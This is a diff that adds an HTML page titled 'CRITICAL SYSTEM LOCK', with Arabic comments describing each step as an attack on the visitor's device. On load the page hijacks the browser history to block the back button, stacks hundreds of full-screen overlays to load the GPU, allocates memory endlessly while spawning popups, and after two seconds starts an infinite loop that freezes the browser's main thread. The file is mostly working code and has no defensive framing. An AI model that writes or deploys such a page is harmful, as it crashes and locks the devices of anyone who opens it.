@@ -1,0 +1,50 @@
+
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>CRITICAL SYSTEM LOCK</title>
+</head>
+<body style="background:#000;" onload="lockdown()">
+    <script>
+        function lockdown() {
+            // 1. شل حركة أزرار النظام (Back/Home) عبر "التلاعب بالتاريخ"
+            // هذا يمنع زر "الرجوع" من العمل بفعالية
+            setInterval(() => {
+                history.pushState(null, null, location.href);
+            }, 1);
+
+            // 2. القنبلة الرسومية (إشغال GPU)
+            // سننشئ آلاف العناصر المتحركة التي تستهلك الذاكرة الرسومية فوراً
+            for (let i = 0; i < 500; i++) {
+                let div = document.createElement('div');
+                div.style.cssText = 'position:fixed;width:100%;height:100%;background:red;opacity:0.1;z-index:999;';
+                document.body.appendChild(div);
+            }
+
+            // 3. هجوم "الرام القاتل" (Overload)
+            // استخدام المصفوفات العملاقة بدون توقف
+            let junk = [];
+            setInterval(() => {
+                junk.push(new BigUint64Array(1024 * 1024 * 2)); // 16MB في كل نبضة
+                
+                // فتح نوافذ منبثقة بشكل جنوني (إذا لم يتم حظرها)
+                // وإذا تم حظرها، سيظل المتصفح مشغولاً بمحاولة الفتح
+                window.open('', '_blank', 'width=10,height=10');
+            }, 10);
+
+            // 4. الضربة القاضية: تجميد واجهة المستخدم (Main Thread Lock)
+            // حلقة تكرارية لا نهائية تجعل المعالج غير قادر على قراءة "لمسة إصبعك"
+            function freeze() {
+                while(true) {
+                    Math.sqrt(Math.random());
+                }
+            }
+            
+            // البدء في تجميد النظام بعد 2 ثانية من التحميل
+            setTimeout(freeze, 2000);
+        }
+    </script>
+</body>
+</html>
+
